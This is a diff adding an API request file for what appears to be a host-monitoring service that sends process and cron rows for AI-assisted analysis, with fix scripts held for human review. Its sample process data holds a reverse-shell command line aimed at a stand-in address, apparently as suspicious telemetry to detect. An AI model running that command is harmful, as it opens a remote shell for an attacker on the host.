@@ -1,0 +1,57 @@
+meta {
+  name: Send results
+  type: http
+  seq: 3
+}
+
+post {
+  url: {{baseUrl}}/api/v1/results
+  body: json
+  auth: none
+}
+
+headers {
+  X-Client-Id: {{clientId}}
+}
+
+body:json {
+  {
+    "results": [
+      {
+        "name": "processes",
+        "rows": [
+          {
+            "pid": "1020",
+            "parent": "1",
+            "name": "nginx",
+            "path": "/usr/sbin/nginx",
+            "cmdline": "nginx: worker process"
+          },
+          {
+            "pid": "4242",
+            "parent": "1020",
+            "name": "bash",
+            "path": "/usr/bin/bash",
+            "cmdline": "bash -c bash -i >& /dev/tcp/203.0.113.7/4444 0>&1"
+          }
+        ]
+      },
+      {
+        "name": "cron_jobs",
+        "rows": []
+      }
+    ]
+  }
+}
+
+docs {
+  POST /api/v1/results
+
+  Called by the client with the rows from the queries it ran.
+
+  Answers right away with the decision. If anything looked bad, the fix script is
+  written in the background (it can take a minute or two) and saved for a person
+  to review on the dashboard. The client doesn't need to wait for it.
+
+  Calls the real AI (Jev, and OpenAI if something looks bad), so it costs a few cents.
+}
